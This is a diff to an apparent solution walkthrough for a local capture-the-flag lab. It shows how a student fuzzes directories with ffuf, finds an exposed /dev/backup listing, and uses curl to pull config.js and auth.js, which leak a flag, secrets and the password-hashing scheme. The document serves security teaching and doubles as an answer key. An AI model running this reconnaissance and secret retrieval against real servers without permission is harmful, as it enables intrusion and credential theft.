@@ -31,12 +31,11 @@ Dev mode (no `CTFW_FLAG_KEY`) prints the base dev flags `FLAG{base}`; behind CTF
 gets their own `FLAG{base_<12hex>}`.
 
 ### F1 — directory listing → leaked config (A05 → A02)
-A student first wastes time on login (see dead end), then fuzzes directories:
+A student first wastes time on login (see dead end), then fuzzes directories. `dir-list.txt` contains
+the path `dev/backup` directly, so one single-level pass finds it (recursion also works):
 ```bash
 ffuf -w wordlists/dir-list.txt -u http://localhost:4000/FUZZ -mc 200,301,302,403
-#   -> /dev  then recurse:
-ffuf -w wordlists/dir-list.txt -u http://localhost:4000/dev/FUZZ -mc 200,301,302,403
-#   -> /dev/backup/  (Apache-style autoindex)
+#   -> dev/backup  (Apache-style autoindex)   [also: dev, then recurse into /dev/FUZZ]
 curl -s http://localhost:4000/dev/backup/            # lists auth.js, config.js, notes.txt, package.json
 curl -s http://localhost:4000/dev/backup/config.js   # F1 flag + the secrets
 curl -s http://localhost:4000/dev/backup/auth.js     # shows md5(pepper+pw) and HS256 sign
